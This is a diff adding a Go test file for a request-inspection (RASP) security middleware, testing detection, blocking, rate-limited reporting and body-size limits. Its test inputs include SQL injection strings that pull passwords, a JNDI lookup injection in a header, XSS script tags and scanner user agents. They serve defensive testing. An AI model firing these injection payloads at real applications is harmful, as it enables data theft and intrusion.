@@ -1,0 +1,192 @@
+package rasp
+
+import (
+	"context"
+	"encoding/json"
+	"io"
+	"net/http"
+	"net/http/httptest"
+	"strings"
+	"sync"
+	"testing"
+	"time"
+
+	"github.com/enrichoalkalas01/mytracelight-go"
+)
+
+type captured struct {
+	mu     sync.Mutex
+	events []*mytracelight.Event
+}
+
+func (c *captured) all() []*mytracelight.Event {
+	c.mu.Lock()
+	defer c.mu.Unlock()
+	return append([]*mytracelight.Event(nil), c.events...)
+}
+
+func testHub(t *testing.T) (*mytracelight.Hub, *captured) {
+	t.Helper()
+	c := &captured{}
+	client, err := mytracelight.NewClient(mytracelight.ClientOptions{
+		Dsn:       "http://public@example.com/1",
+		Transport: &mytracelight.MockTransport{},
+		BeforeSend: func(e *mytracelight.Event, _ *mytracelight.EventHint) *mytracelight.Event {
+			c.mu.Lock()
+			c.events = append(c.events, e)
+			c.mu.Unlock()
+			return e
+		},
+	})
+	if err != nil {
+		t.Fatal(err)
+	}
+	return mytracelight.NewHub(client, mytracelight.NewScope()), c
+}
+
+func serve(h http.Handler, method, target, ct, body string, hdr map[string]string) *httptest.ResponseRecorder {
+	var rd io.Reader
+	if body != "" {
+		rd = strings.NewReader(body)
+	}
+	req := httptest.NewRequest(method, target, rd)
+	if ct != "" {
+		req.Header.Set("Content-Type", ct)
+	}
+	for k, v := range hdr {
+		req.Header.Set(k, v)
+	}
+	w := httptest.NewRecorder()
+	h.ServeHTTP(w, req)
+	return w
+}
+
+func echo() http.Handler {
+	return http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+		b, _ := io.ReadAll(r.Body)
+		_, _ = w.Write(b)
+	})
+}
+
+func TestMiddlewareMonitorReports(t *testing.T) {
+	hub, cap := testHub(t)
+	a := New(Config{Hub: hub})
+	w := serve(a.Handler(echo()), "POST", "/search?q=1%27%20UNION%20SELECT%20password%20FROM%20users--", "application/json", `{"comment":"hello"}`,
+		map[string]string{"User-Agent": "sqlmap/1.7", "Authorization": "Bearer ${jndi:ldap://x/a}"})
+	if w.Code != 200 || w.Body.String() != `{"comment":"hello"}` {
+		t.Fatalf("monitor must pass the request and keep the body: %d %q", w.Code, w.Body.String())
+	}
+	evs := cap.all()
+	rulesSeen := map[string]*mytracelight.Event{}
+	for _, e := range evs {
+		rulesSeen[e.Tags["rasp.rule"]] = e
+	}
+	e := rulesSeen["sqli.union_select"]
+	if e == nil || rulesSeen["scanner.user_agent"] == nil {
+		t.Fatalf("events: %v", rulesSeen)
+	}
+	if _, ok := rulesSeen["jndi.lookup"]; ok {
+		t.Error("credential headers must not be inspected")
+	}
+	rc := e.Contexts["rasp"]
+	if e.Tags["mytracelight.rasp"] != "1" || rc["blocked"] != false || rc["location"] != "query" || rc["param"] != "q" ||
+		rc["route"] != "/search" || rc["method"] != "POST" || rc["severity"] != "high" || rc["user_agent"] != "sqlmap/1.7" {
+		t.Errorf("event shape: tags=%v rasp=%v", e.Tags, rc)
+	}
+	if e.User.IPAddress != "192.0.2.1" || e.Transaction != "POST /search" || e.Level != mytracelight.LevelWarning {
+		t.Errorf("event fields: %+v %q", e.User, e.Transaction)
+	}
+}
+
+func TestMiddlewareBlock(t *testing.T) {
+	hub, cap := testHub(t)
+	a := New(Config{Hub: hub, Mode: ModeBlock, Categories: map[Category]Mode{CategoryScanner: ModeMonitor}})
+	called := false
+	h := a.Handler(http.HandlerFunc(func(http.ResponseWriter, *http.Request) { called = true }))
+
+	w := serve(h, "POST", "/comments", "application/x-www-form-urlencoded", "text=%3Cscript%3Ealert(1)%3C%2Fscript%3E", nil)
+	if w.Code != 403 || called {
+		t.Fatalf("want 403, got %d (handler called %v)", w.Code, called)
+	}
+	var body map[string]string
+	if err := json.Unmarshal(w.Body.Bytes(), &body); err != nil || body["request_id"] == "" || w.Header().Get(RequestIDHeader) != body["request_id"] {
+		t.Fatalf("block body: %s %v", w.Body.String(), err)
+	}
+	evs := cap.all()
+	if len(evs) != 1 || string(evs[0].EventID) != body["request_id"] || evs[0].Contexts["rasp"]["blocked"] != true {
+		t.Fatalf("blocked event must carry the request id: %+v", evs)
+	}
+
+	// Scanner in monitor mode: reported, not blocked.
+	called = false
+	w = serve(h, "GET", "/", "", "", map[string]string{"User-Agent": "Nikto/2.5"})
+	if w.Code != 200 || !called {
+		t.Fatalf("scanner is monitor-only: %d", w.Code)
+	}
+
+	// Benign traffic.
+	called = false
+	w = serve(h, "POST", "/users?page=2", "application/json", `{"name":"Conan O'Brien","bio":"I like SQL; see https://example.com"}`, map[string]string{"Cookie": "session=abc123; theme=dark"})
+	if w.Code != 200 || !called {
+		t.Fatalf("benign request blocked: %d %s", w.Code, w.Body.String())
+	}
+}
+
+func TestMiddlewareSinkContext(t *testing.T) {
+	a := New(Config{Mode: ModeBlock, Categories: map[Category]Mode{CategorySQLi: ModeMonitor}})
+	var sinkErr error
+	h := a.Handler(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+		a.Update(Config{Mode: ModeBlock}) // inspection already passed in monitor mode
+		sinkErr = CheckSQL(r.Context(), "SELECT * FROM t WHERE name = '"+r.URL.Query().Get("name")+"'")
+		if WriteBlocked(w, sinkErr) {
+			return
+		}
+	}))
+	w := serve(h, "GET", "/t?name=x%27%20or%20%27a%27%3D%27a", "", "", nil)
+	if _, ok := IsBlocked(sinkErr); !ok || w.Code != 403 {
+		t.Fatalf("sink must see the request inputs: %v %d", sinkErr, w.Code)
+	}
+}
+
+func TestRateLimitedReporting(t *testing.T) {
+	hub, cap := testHub(t)
+	var detections int
+	a := New(Config{Hub: hub, ReportBurst: 3, ReportsPerMinute: 1, DedupeWindow: time.Hour, OnDetection: func(context.Context, Detection) { detections++ }})
+	h := a.Handler(echo())
+	for i := 0; i < 20; i++ {
+		serve(h, "GET", "/a?x=%3Cscript%3E", "", "", nil)
+	}
+	for i := 0; i < 5; i++ {
+		serve(h, "GET", "/b?x=%3Cscript%3E", "", "", nil)
+	}
+	if detections != 25 {
+		t.Errorf("every detection is seen by OnDetection: %d", detections)
+	}
+	if n := len(cap.all()); n != 2 {
+		t.Errorf("dedupe per rule/route: want 2 events, got %d", n)
+	}
+	l := &limiter{}
+	l.init(Config{ReportBurst: 2, ReportsPerMinute: 60, DedupeWindow: time.Second})
+	now := time.Now()
+	ok1, _ := l.allow("a", now)
+	ok2, _ := l.allow("a", now)
+	ok3, _ := l.allow("b", now)
+	ok4, _ := l.allow("c", now)
+	ok5, sup := l.allow("a", now.Add(2*time.Second))
+	if !ok1 || ok2 || !ok3 || ok4 || !ok5 || sup != 1 {
+		t.Errorf("limiter: %v %v %v %v %v suppressed=%d", ok1, ok2, ok3, ok4, ok5, sup)
+	}
+}
+
+func TestBodyLimit(t *testing.T) {
+	a := New(Config{Mode: ModeBlock, MaxBodyBytes: 16})
+	payload := strings.Repeat("a", 32) + "<script>alert(1)</script>"
+	w := serve(a.Handler(echo()), "POST", "/", "text/plain", payload, nil)
+	if w.Code != 200 || w.Body.String() != payload {
+		t.Fatalf("payload beyond the inspected prefix passes, body intact: %d", w.Code)
+	}
+	w = serve(a.Handler(echo()), "POST", "/", "application/octet-stream", "<script>alert(1)</script>", nil)
+	if w.Code != 200 {
+		t.Fatal("binary bodies are not inspected")
+	}
+}
